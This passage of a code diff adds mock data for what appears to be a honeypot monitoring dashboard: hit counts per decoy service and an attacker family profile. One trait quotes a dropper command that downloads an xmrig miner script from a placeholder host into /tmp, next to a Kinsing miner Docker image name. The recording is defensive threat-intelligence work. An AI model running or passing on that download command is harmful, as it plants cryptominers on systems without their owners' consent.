+    wp:{hits:960,big:860,last:ag(3)},ollama:{hits:410,big:37,last:ag(6)},vector:{hits:26,big:5,last:ag(200)},agentbait:{hits:61,big:23,last:ag(40)},gateway:{hits:19,big:7,last:ag(95)},canary:{hits:12,big:12,last:ag(1)},burner:{hits:388,big:388,extra:137,last:ag(1)},aiop:{hits:3,big:3,last:ag(16)},docker:{hits:1840,big:63,last:ag(3)},bait:{hits:44,big:44,last:ag(25)},es:{hits:310,big:12,last:ag(90)},eth:{hits:120,big:3,last:ag(700)},redis:{hits:540,big:61,last:ag(8)},weblogic:{hits:640,big:9,last:ag(35)},pulsar:{hits:88,big:2,last:ag(150)},btc:{hits:1302,big:14,last:ag(11)},galah:{hits:230,big:6,last:ag(42)},gopot:{hits:57,big:9,last:ag(70)},smtp:{hits:2841,big:163,last:ag(4)},pop3:{hits:912,big:118,last:ag(9)},imap:{hits:1404,big:201,last:ag(7)},ftp:{hits:376,big:41,last:ag(23)},adb:{hits:519,big:88,last:ag(13)}};
   const M=(ip,name,species,rarity,cc,country)=>({ip,name,species,rarity,cc,country});
   FAM=[{id:'a1',name:'Rusty Hydra',size:14,countries:6,first:ag(60*24*9),last:ag(3),
       traits:[{kind:'host',label:'same dropper host',value:'[link]',n:11},{kind:'script',label:'same opening script',value:'cd /tmp ⏎ wget http://URL/xmrig.sh ⏎ chmod 0 xmrig.sh',n:9},{kind:'image',label:'same Docker image',value:'kinsing/miner:latest',n:4}],
